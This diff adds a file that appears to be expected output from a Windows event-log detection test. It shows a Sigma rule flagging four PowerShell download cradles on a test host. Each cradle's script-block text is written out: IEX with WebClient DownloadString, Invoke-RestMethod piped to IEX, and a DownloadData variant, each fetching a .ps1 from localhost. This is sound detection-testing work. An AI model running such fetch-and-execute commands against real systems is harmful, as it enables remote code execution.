@@ -1,0 +1,47 @@
+[38;5;10m
+[+] Group: Sigma[0m
+┌─────────────────────┬──────────────────────────────┬───────┬──────────────────────────────┬──────────┬───────────┬────────────┬──────────────────────────────────────────┐
+│      timestamp      │          detections          │ count │    Event.System.Provider     │ Event ID │ Record ID │  Computer  │                Event Data                │
+├─────────────────────┼──────────────────────────────┼───────┼──────────────────────────────┼──────────┼───────────┼────────────┼──────────────────────────────────────────┤
+│ 2026-12-09 19:39:55 │ ‣ PowerShell Download Cradle │ 1     │ Microsoft-Windows-PowerShell │ 4104     │ 630       │ wtdl-win01 │ MessageNumber: 1                         │
+│                     │ Executes Remote Code         │       │                              │          │           │            │ ScriptBlockText: 'IEX (New-Object Net.We │
+│                     │ in Memory                    │       │                              │          │           │            │ bClient).DownloadString(''http://127.0.0 │
+│                     │                              │       │                              │          │           │            │ .1:8402/WTDL-Test-WTD-002.ps1'') # WTDL- │
+│                     │                              │       │                              │          │           │            │ Test WTD-002 cradle: webclient-short'    │
+│                     │                              │       │                              │          │           │            │ ScriptBlockId: e23eed6a-8a02-41b5-a0db-5 │
+│                     │                              │       │                              │          │           │            │ c95e6177ae5                              │
+│                     │                              │       │                              │          │           │            │ MessageTotal: 1                          │
+│                     │                              │       │                              │          │           │            │ Path: ''                                 │
+├─────────────────────┼──────────────────────────────┼───────┼──────────────────────────────┼──────────┼───────────┼────────────┼──────────────────────────────────────────┤
+│ 2026-12-09 19:39:58 │ ‣ PowerShell Download Cradle │ 1     │ Microsoft-Windows-PowerShell │ 4104     │ 636       │ wtdl-win01 │ MessageNumber: 1                         │
+│                     │ Executes Remote Code         │       │                              │          │           │            │ ScriptBlockText: 'Invoke-Expression ((Ne │
+│                     │ in Memory                    │       │                              │          │           │            │ w-Object System.Net.WebClient).DownloadS │
+│                     │                              │       │                              │          │           │            │ tring(''http://127.0.0.1:8402/WTDL-Test- │
+│                     │                              │       │                              │          │           │            │ WTD-002.ps1'')) # WTDL-Test WTD-002 crad │
+│                     │                              │       │                              │          │           │            │ le: webclient-long'                      │
+│                     │                              │       │                              │          │           │            │ ScriptBlockId: 42b058df-c745-4e0e-8004-9 │
+│                     │                              │       │                              │          │           │            │ 85370e586ea                              │
+│                     │                              │       │                              │          │           │            │ MessageTotal: 1                          │
+│                     │                              │       │                              │          │           │            │ Path: ''                                 │
+├─────────────────────┼──────────────────────────────┼───────┼──────────────────────────────┼──────────┼───────────┼────────────┼──────────────────────────────────────────┤
+│ 2026-12-09 19:40:03 │ ‣ PowerShell Download Cradle │ 1     │ Microsoft-Windows-PowerShell │ 4104     │ 642       │ wtdl-win01 │ MessageNumber: 1                         │
+│                     │ Executes Remote Code         │       │                              │          │           │            │ ScriptBlockText: 'Invoke-RestMethod -Uri │
+│                     │ in Memory                    │       │                              │          │           │            │  ''http://127.0.0.1:8402/WTDL-Test-WTD-0 │
+│                     │                              │       │                              │          │           │            │ 02.ps1'' | IEX # WTDL-Test WTD-002 cradl │
+│                     │                              │       │                              │          │           │            │ e: restmethod-pipe'                      │
+│                     │                              │       │                              │          │           │            │ ScriptBlockId: 3a0695ed-38a8-457e-9f7b-8 │
+│                     │                              │       │                              │          │           │            │ 40959a0cf00                              │
+│                     │                              │       │                              │          │           │            │ MessageTotal: 1                          │
+│                     │                              │       │                              │          │           │            │ Path: ''                                 │
+├─────────────────────┼──────────────────────────────┼───────┼──────────────────────────────┼──────────┼───────────┼────────────┼──────────────────────────────────────────┤
+│ 2026-12-09 19:40:06 │ ‣ PowerShell Download Cradle │ 1     │ Microsoft-Windows-PowerShell │ 4104     │ 648       │ wtdl-win01 │ MessageNumber: 1                         │
+│                     │ Executes Remote Code         │       │                              │          │           │            │ ScriptBlockText: 'IEX ([Text.Encoding]:: │
+│                     │ in Memory                    │       │                              │          │           │            │ UTF8.GetString((New-Object Net.WebClient │
+│                     │                              │       │                              │          │           │            │ ).DownloadData(''http://127.0.0.1:8402/W │
+│                     │                              │       │                              │          │           │            │ TDL-Test-WTD-002.ps1''))) # WTDL-Test WT │
+│                     │                              │       │                              │          │           │            │ D-002 cradle: webclient-downloaddata'    │
+│                     │                              │       │                              │          │           │            │ ScriptBlockId: 7bc7db0a-7c39-44a2-ac6c-2 │
+│                     │                              │       │                              │          │           │            │ 164beab3fbf                              │
+│                     │                              │       │                              │          │           │            │ MessageTotal: 1                          │
+│                     │                              │       │                              │          │           │            │ Path: ''                                 │
+└─────────────────────┴──────────────────────────────┴───────┴──────────────────────────────┴──────────┴───────────┴────────────┴──────────────────────────────────────────┘
